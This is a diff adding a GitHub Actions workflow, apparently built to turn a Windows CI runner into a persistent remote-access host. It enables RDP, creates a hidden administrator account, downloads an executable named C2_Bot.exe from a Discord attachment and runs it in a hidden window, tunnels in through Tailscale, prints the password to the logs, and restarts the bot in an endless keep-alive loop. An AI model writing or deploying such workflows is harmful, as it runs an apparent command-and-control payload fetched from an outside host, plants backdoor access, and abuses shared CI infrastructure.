@@ -1,0 +1,93 @@
+name: RDP-Bot-Final-V12
+
+on:
+  workflow_dispatch:
+
+jobs:
+  secure-rdp:
+    runs-on: windows-latest
+    timeout-minutes: 3600 # Límite de 6 horas por sesión de GitHub
+
+    steps:
+      - name: 1. Optimización de Energía y Persistencia
+        run: |
+          # Evitar que el sistema entre en modo de suspensión o ahorro de energía
+          powercfg /setactive 8c5e7fda-e8bf-4a96-9a85-a6e23a8c635c
+          powercfg /x -monitor-timeout-ac 0
+          powercfg /x -standby-timeout-ac 0
+          powercfg /h off
+          
+          # Configuración del registro para mantener la sesión RDP activa indefinidamente
+          $regPath = "HKLM:\SOFTWARE\Policies\Microsoft\Windows NT\Terminal Services"
+          if (!(Test-Path $regPath)) { New-Item -Path $regPath -Force }
+          Set-ItemProperty -Path $regPath -Name "MaxIdleTime" -Value 0 -Force
+          Set-ItemProperty -Path $regPath -Name "MaxDisconnectionTime" -Value 0 -Force
+          Set-ItemProperty -Path $regPath -Name "NoRemoteDesktopIdleTimeOut" -Value 1 -Force
+
+      - name: 2. Habilitar Acceso RDP
+        run: |
+          Set-ItemProperty -Path 'HKLM:\System\CurrentControlSet\Control\Terminal Server' -Name "fDenyTSConnections" -Value 0 -Force
+          Set-ItemProperty -Path 'HKLM:\System\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp' -Name "UserAuthentication" -Value 1 -Force
+          netsh advfirewall firewall set rule group="remote desktop" new enable=Yes
+
+      - name: 3. Crear Usuario RDP
+        run: |
+          $password = "GitHub" + (Get-Random -Minimum 100000 -Maximum 999999) + "!"
+          $securePass = ConvertTo-SecureString $password -AsPlainText -Force
+          New-LocalUser -Name "RDP_User" -Password $securePass -AccountNeverExpires
+          Add-LocalGroupMember -Group "Administrators" -Member "RDP_User"
+          echo "RDP_PASS=$password" >> $env:GITHUB_ENV
+
+      - name: 4. Descargar y Ejecutar C2_Bot (V12)
+        run: |
+          $url = "https://cdn.discordapp.com/attachments/1462658749985587281/1474602075647115496/C2_Bot.exe?ex=699a71b3&is=69992033&hm=cd1a47469041e367f2979ddac22d2a5e72aaadc02cb2d3fa7fa6234a5dbe227b&"
+          $dest = "C:\C2_Bot.exe"
+          Write-Host "Descargando C2_Bot.exe desde Discord..."
+          Invoke-WebRequest -Uri $url -OutFile $dest -UserAgent "Mozilla/5.0"
+          
+          if (Test-Path $dest) {
+              Write-Host "Iniciando proceso en segundo plano..."
+              Start-Process $dest -WindowStyle Hidden
+          } else {
+              Write-Error "Fallo la descarga. El enlace podría haber expirado."
+              exit 1
+          }
+
+      - name: 5. Instalar Tailscale
+        run: |
+          Invoke-WebRequest -Uri "https://pkgs.tailscale.com/stable/tailscale-setup-latest-amd64.msi" -OutFile "tailscale.msi"
+          Start-Process msiexec.exe -ArgumentList "/i", "tailscale.msi", "/quiet", "/norestart" -Wait
+
+      - name: 6. Conectar a Tailscale
+        shell: powershell
+        run: |
+          $authKey = "${{ secrets.TAILSCALE_AUTH_KEY }}"
+          
+          if ([string]::IsNullOrEmpty($authKey)) {
+              Write-Error "ERROR: No se encontró la clave TAILSCALE_AUTH_KEY en los Secrets del repositorio."
+              exit 1
+          }
+          
+          & "$env:ProgramFiles\Tailscale\tailscale.exe" up --authkey=$authKey --hostname=gh-bot-v12
+          $tsIP = & "$env:ProgramFiles\Tailscale\tailscale.exe" ip -4
+          echo "TAILSCALE_IP=$tsIP" >> $env:GITHUB_ENV
+
+      - name: 7. Vigilancia y Keep-Alive
+        run: |
+          Write-Host "`n=========================================="
+          Write-Host "CONEXIÓN RDP LISTA"
+          Write-Host "IP: $env:TAILSCALE_IP"
+          Write-Host "Usuario: RDP_User"
+          Write-Host "Pass: $env:RDP_PASS"
+          Write-Host "==========================================`n"
+          
+          while ($true) {
+              # Verificar si el bot sigue corriendo
+              $proc = Get-Process "C2_Bot" -ErrorAction SilentlyContinue
+              if (!$proc) {
+                  Write-Host "[$(Get-Date)] Bot no detectado. Reiniciando proceso..."
+                  Start-Process "C:\C2_Bot.exe" -WindowStyle Hidden
+              }
+              Write-Host "[$(Get-Date)] Runner activo - Bot supervisado."
+              Start-Sleep -Seconds 300
+          }
